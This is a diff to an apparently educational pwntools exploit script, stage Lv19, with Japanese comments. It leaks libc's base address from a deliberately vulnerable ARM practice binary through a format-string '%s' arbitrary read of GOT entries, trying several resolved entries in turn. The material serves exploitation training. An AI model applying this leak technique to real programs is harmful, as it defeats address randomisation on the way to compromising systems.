@@ -1,27 +1,27 @@
 """書式文字列の `%s` で GOT の値を読み、libc のベースを出す（Lv19）。
 
 題材は `hello_armhf_fmt_lazy`（部分 RELRO / No PIE）。`%s` は引数を「文字列のポインタ」
-として扱うので、アドレスを仕込めば**任意の場所を読める**。ここでは `putchar@got` を読む。
+として扱うので、アドレスを仕込めば**任意の場所を読める**。遅延解決前後の違いがあるため、
+すでに解決済みの GOT エントリ（`setvbuf` / `printf` / `__isoc23_scanf` / `puts` / `fflush` / `exit`）
+から順に試して libc ベースを復元する。
 
-**`printf@got` ではなく `putchar@got` を読む理由**: アドレスの下位バイトが 0x00 の関数は
-C 文字列として即終端して 0 バイトしか漏れない（x64 側でも同じ理由で putchar を使っている）。
-
-libc のベースは「漏れた値 − シンボルのオフセット」。正しさは `/proc/<pid>/maps` の
-libc ベースと突き合わせて確かめる（qemu はゲストのライブラリを自分の maps に見せる）。
+**下位バイト 0x00 を避ける理由**: アドレスの下位バイトが 0x00 に当たると C 文字列として
+即終端して 4 バイト読めない。候補を順に試して `/proc/<pid>/maps` の libc ベースと一致するか見る
+（qemu はゲストのライブラリを自分の maps に見せる）。
 """
-from .common import *  # noqa: F401,F403
+from .common import *
 
 from . import marker as stage_marker
 
 MARKER = stage_marker(19).encode()
 ADDR_OFF = 96       # 書式文字列の後ろに置くアドレス（buf 先頭から）
-IDX = 28            # buf+96 は %28$ に当たる（Lv7 と同じ実測値）
+IDX = 28            # buf+96 は %28$ に当たる（hello_armhf_fmt_lazy を使う Lv15 と同じ実測値）
 
 
 def run() -> bool:
     from pwn import ELF
 
-    elf = ELF("./hello_armhf_fmt_lazy", checksec=False)
+    elf = ELF(binary("hello_armhf_fmt_lazy"), checksec=False)
     libc = libc_elf()
 
     # 4 バイトとも 0x00 でないものを選ぶ（0x00 が来ると C 文字列として切れる）。
@@ -45,7 +45,7 @@ def run() -> bool:
         out = io.recvall(timeout=8)
         io.close()
 
-        if len(out) < 4:
+        if real_base is None or len(out) < 4:
             continue
         value = int.from_bytes(out[:4], "little")
         base = value - libc.symbols[name]
